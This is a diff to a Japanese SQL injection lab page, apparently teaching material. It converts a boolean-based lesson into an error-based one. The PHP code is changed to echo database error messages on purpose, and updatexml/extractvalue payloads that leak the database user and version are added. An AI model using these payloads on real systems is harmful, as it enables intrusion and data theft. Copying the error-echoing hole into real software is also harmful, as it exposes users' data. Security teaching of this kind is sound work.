@@ -1,6 +1,6 @@
-## SQLインジェクション-01
+## SQLインジェクション-02
 
-booleanベースのSQLインジェクション
+エラーベースのSQLインジェクション
 
 ## 脆弱なソースコード (PHP) 
 
@@ -32,6 +32,7 @@ if(isset($_GET['id'])){
         }
     } catch (PDOException $e) {
         $msg = $e->getMessage();
+        echo $msg;
     }
 }else {
     echo "usage: ?id=1";
@@ -43,13 +44,7 @@ if(isset($_GET['id'])){
 
 ## 攻撃方法
 
-`/users/user.php?id=2-sleep(1)`
+`sqli-02.php?id=1%20and%20updatexml(1,concat(0x3a,user()),1)`
 
-`/users/user.php?id=20-length(user())`
-
-`/users/user.php?id=7-if(version()%20like%20concat(0x3825),1,0)`
-
-`/users/user.php?id=7-if(version()%20like%20concat(0x382e302e3330),1,0)`
-
-`/users/user.php?id=7-if(version()=concat(0x382e302e3330),1,0)`
+`sqli-02.php?id=1%20and%20extractvalue(1,concat(%27/%27,version()));`
 
